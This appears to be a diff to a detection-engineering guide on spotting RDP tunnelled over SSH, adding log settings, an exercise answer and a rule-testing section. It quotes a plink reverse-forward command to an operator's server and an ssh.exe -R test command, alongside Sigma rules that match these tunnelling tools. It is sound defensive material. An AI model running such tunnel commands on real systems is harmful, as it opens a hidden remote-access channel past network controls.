@@ -9,6 +9,13 @@ Source: https://detection.studio/docs/deeper/rdp-tunnelling
 > 2. Add a process rule for `plink` and `ssh` with a remote forward to port 3389 or a reverse SOCKS forward, matching plink by `OriginalFileName`.
 > 3. Exclude servers where admins tunnel RDP through a local OpenSSH server in a [filter file](https://detection.studio/docs/filtering), by host and account.
 
+## Logs to collect
+
+| Log | Setting |
+| --- | --- |
+| Security 4624 | Audit "Logon" for success |
+| Windows process creation | [Sysmon](https://detection.studio/docs/coverage/telemetry#sysmon) event 1, an EDR sensor, or Security 4688 with [command lines on](https://detection.studio/docs/coverage/telemetry#windows-audit-policy). 4688 has no `OriginalFileName`. |
+
 ## The attack
 
 A compromised workstation behind NAT can't accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. `plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10` opens an SSH session to their server and publishes the workstation's RDP port there. They then connect their RDP client to `127.0.0.1:13389` on their own server. The session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
@@ -19,7 +26,7 @@ Event 4624 on the workstation records that logon with `LogonType` `10` (RemoteIn
 
 This rule keys on the address most write-ups show.
 
-```sigma live exercise targets="splunk,esql@ecs_windows,kusto@azure_monitor" focus="6-9"
+```sigma live exercise focus="6-9"
 title: RDP logon from loopback
 logsource:
   product: windows
@@ -44,11 +51,12 @@ The rule misses the IPv6 tunnel and alerts on a console logon. Before reading on
 
 ## How to fix it
 
-Interactive console logons also report `127.0.0.1`, so the rule needs `LogonType` `10` to mean RDP. The `cidr` modifier covers the whole `127.0.0.0/8` range, because a tunnel can target `127.0.0.2` as easily as `127.0.0.1`, and a second value covers `::1`. The `kusto@azure_monitor` tab shows the range becoming `ipv4_is_in_range`, which you should check in your own backend. Some convert it to a `127.*` wildcard instead.
+> [!SUCCESS]- Show the answer
+> Interactive console logons also report `127.0.0.1`, so the rule needs `LogonType` `10` to mean RDP. The `cidr` modifier covers the whole `127.0.0.0/8` range, because a tunnel can target `127.0.0.2` as easily as `127.0.0.1`, and a second value covers `::1`. The `kusto@azure_monitor` tab shows the range becoming `ipv4_is_in_range`, which you should check in your own backend. Some convert it to a `127.*` wildcard instead.
+>
+> Contoso's platform team reaches the payroll servers through an SSH bastion and forwards RDP to the OpenSSH server running on each one. Those sessions also arrive from loopback. The filter file allows that pattern on those hosts for the admin accounts only.
 
-Contoso's platform team reaches the payroll servers through an SSH bastion and forwards RDP to the OpenSSH server running on each one. Those sessions also arrive from loopback. The filter file allows that pattern on those hosts for the admin accounts only.
-
-```sigma live targets="splunk,esql@ecs_windows,kusto@azure_monitor" focus="7-14"
+```sigma live focus="7-14"
 title: RDP logon from loopback
 id: 8a3f6d29-1c4e-4b7a-9e50-3d2b7f1c6a48
 logsource:
@@ -94,7 +102,7 @@ SigmaHQ's [RDP over Reverse SSH Tunnel WFP](https://github.com/SigmaHQ/sigma/blo
 
 The process rule catches the tunnel being built, before anyone logs on, and sometimes on a host where the logon doesn't follow. It follows SigmaHQ's [Potential RDP Tunneling Via Plink](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_plink_susp_tunneling.yml) and [Potential RDP Tunneling Via SSH](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_ssh_rdp_tunneling.yml). Operators rename `plink.exe`, so the process rule also matches the `OriginalFileName` `Plink` that SigmaHQ's renamed-plink rule uses.
 
-```sigma live targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="6-16"
+```sigma live focus="6-16"
 title: RDP forwarded through plink or ssh
 logsource:
   product: windows
@@ -144,6 +152,16 @@ The logon rule also misses a tunnel that ends on a different host, where the ope
 Plink leaves a record of every SSH server it reaches. [Mandiant's RDP tunnelling write-up](https://cloud.google.com/blog/topics/threat-intelligence/bypassing-network-restrictions-through-rdp-tunneling) points to `HKCU\Software\SimonTatham\PuTTY\SshHostKeys`, which holds the host key of each server, renamed binary or not, and to `HKLM\SYSTEM\CurrentControlSet\Services\PortProxy\v4tov4`, where `netsh interface portproxy` stores its forwards. A sweep of both keys across your workstations finds tunnels built before your process logging started. SigmaHQ's New PortProxy Registry Entry Added rule watches the second one live.
 
 Event 4624 isn't the only log with the loopback address. Mandiant lists events 21 (logon) and 25 (reconnection) in `Microsoft-Windows-TerminalServices-LocalSessionManager/Operational`, and mdecrevoisier's rule below reads the address from event 1149 in the RemoteConnectionManager log. They sit outside the Security log. That makes them your fallback on hosts where logon auditing is missing or the Security log has rolled over.
+
+## Testing the rules
+
+`192.0.2.10` is a documentation address, so this connection fails. The process event is written all the same, and the command line rule should alert on it.
+
+```batch
+ssh.exe -N -R 13389:127.0.0.1:3389 nobody@192.0.2.10
+```
+
+[Atomic Red Team](https://detection.studio/docs/detection-as-code/deployment#run-one-atomic-by-hand)'s T1572 test for ngrok runs `ngrok.exe tcp 3389`, which that rule doesn't cover. You catch ngrok when somebody logs on through it, with the loopback rule.
 
 ## Sigma rules on GitHub
 
